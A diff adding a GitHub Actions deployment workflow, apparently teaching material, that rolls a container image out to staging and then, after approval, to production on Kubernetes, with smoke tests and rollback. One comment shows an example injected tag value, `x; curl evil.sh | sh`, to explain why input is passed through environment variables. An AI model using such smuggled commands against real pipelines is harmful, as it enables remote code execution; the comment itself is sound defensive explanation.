@@ -1,0 +1,77 @@
+# Continuous deployment of an already-built image: staging first, then production after a manual approval.
+# Copy to .github/workflows/. In the repository settings create the environments "staging" and "production"
+# (production with required reviewers) and give each a KUBECONFIG secret for its cluster.
+name: deploy
+
+on:
+  workflow_dispatch:
+    inputs:
+      tag:
+        description: "Image tag to deploy (e.g. 1.2.3 or sha-abc1234)"
+        required: true
+
+permissions:
+  contents: read
+
+# one deployment at a time, never cancelled half-way
+concurrency:
+  group: deploy
+  cancel-in-progress: false
+
+env:
+  IMAGE: ghcr.io/${{ github.repository }}/release-demo
+  # user input reaches scripts ONLY through environment variables: writing ${{ inputs.tag }} inside `run:`
+  # would paste it into the script, and a "tag" like `x; curl evil.sh | sh` would be executed
+  TAG: ${{ inputs.tag }}
+
+jobs:
+  staging:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    environment:
+      name: staging
+      url: https://staging.example.com
+    steps:
+      - uses: actions/checkout@v4
+      - uses: azure/setup-kubectl@v4
+      - name: Configure cluster access
+        env:
+          KUBECONFIG_DATA: ${{ secrets.KUBECONFIG }}
+        run: |
+          mkdir -p ~/.kube
+          printf '%s' "$KUBECONFIG_DATA" > ~/.kube/config
+      - name: Apply manifests and roll out the new image
+        run: |
+          kubectl -n staging apply -f topics/28-cicd-cloud/practical/k8s/
+          kubectl -n staging set image deployment/release-demo "app=$IMAGE:$TAG"
+          kubectl -n staging rollout status deployment/release-demo --timeout=5m
+      - name: Smoke test
+        run: curl --fail --retry 5 --retry-delay 5 https://staging.example.com/actuator/health/readiness
+      - name: Roll back on failure
+        if: failure()
+        run: kubectl -n staging rollout undo deployment/release-demo
+
+  production:
+    needs: staging                         # only after staging is healthy
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    environment:
+      name: production                     # waits here until a required reviewer approves
+      url: https://www.example.com
+    steps:
+      - uses: actions/checkout@v4
+      - uses: azure/setup-kubectl@v4
+      - name: Configure cluster access
+        env:
+          KUBECONFIG_DATA: ${{ secrets.KUBECONFIG }}
+        run: |
+          mkdir -p ~/.kube
+          printf '%s' "$KUBECONFIG_DATA" > ~/.kube/config
+      - name: Roll out
+        run: |
+          kubectl -n production apply -f topics/28-cicd-cloud/practical/k8s/
+          kubectl -n production set image deployment/release-demo "app=$IMAGE:$TAG"
+          kubectl -n production rollout status deployment/release-demo --timeout=10m
+      - name: Roll back on failure
+        if: failure()
+        run: kubectl -n production rollout undo deployment/release-demo
